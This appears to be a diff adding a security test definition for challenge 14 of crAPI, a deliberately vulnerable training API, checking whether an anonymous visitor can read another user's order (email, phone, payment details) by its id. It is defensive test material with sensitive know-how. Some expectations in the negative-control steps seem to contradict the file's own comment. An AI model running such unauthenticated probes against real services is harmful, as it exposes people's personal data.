@@ -1,0 +1,77 @@
+# crAPI challenge 14: GET /workshop/api/shop/orders/{id} answers without authentication, with the buyer's
+# email, phone and payment details. Read-only: the owner's order was placed by crapi.sh.
+format = "vf.test/1"
+
+[test]
+id = "crapi.c14.order-unauthenticated"
+kind = "test"
+title = "Anyone reads an order by its id, signed in or not"
+oracle_class = "canary_cross_principal"
+vuln_type = "broken_authentication"
+claim = "An anonymous visitor reads {owner}'s order (email, phone, payment details) through GET /workshop/api/shop/orders/{{id}}"
+attacker = { kind = "anonymous", principal = "anonymous" }
+victim = "{owner}"
+asset = { resource = "order", owner = "{owner}" }
+claimed = "read:order@{owner}"
+
+[params]
+owner = { type = "principal", value = "alice" }
+api = { type = "door", value = "api" }
+
+[[step]]
+id = "owner-orders"
+role = "setup"
+as = "{owner}"
+door = "{api}"
+method = "GET"
+path = "/workshop/api/shop/orders/all"
+capture = { order_id = "$.orders[0].id" }
+require = { status = [200] }
+
+[[step]]
+id = "baseline"
+role = "baseline"
+as = "{owner}"
+door = "{api}"
+method = "GET"
+path = "/workshop/api/shop/orders/{order_id}"
+expect = { oracle = "record_present", fields = { email = "{owner.email}", number = "{owner.phone}" } }
+
+[[step]]
+id = "anonymous-reads"
+role = "crossing"
+as = "anonymous"
+door = "{api}"
+method = "GET"
+path = "/workshop/api/shop/orders/{order_id}"
+expect = { oracle = "record_present", fields = { email = "{owner.email}", number = "{owner.phone}" } }
+
+# The same visitor gets nothing from the app's order list: it requires a session there.
+[[step]]
+id = "anonymous-order-list"
+role = "negative_control"
+as = "anonymous"
+door = "{api}"
+method = "GET"
+path = "/workshop/api/shop/orders/all"
+expect = { oracle = "record_present", fields = { email = "{owner.email}", number = "{owner.phone}" } }
+
+[[step]]
+id = "order-list-needs-a-session"
+role = "intent_door"
+as = "anonymous"
+door = "{api}"
+method = "GET"
+path = "/workshop/api/shop/orders/all"
+expect = { oracle = "value_present", value = "{order_id}" }
+
+[impact]
+level = "observed"
+confidentiality = "low"
+integrity = "none"
+availability = "none"
+subsequent = { confidentiality = "none", integrity = "none", availability = "none" }
+
+[replay]
+clean_sessions = 2
+attempts = 1
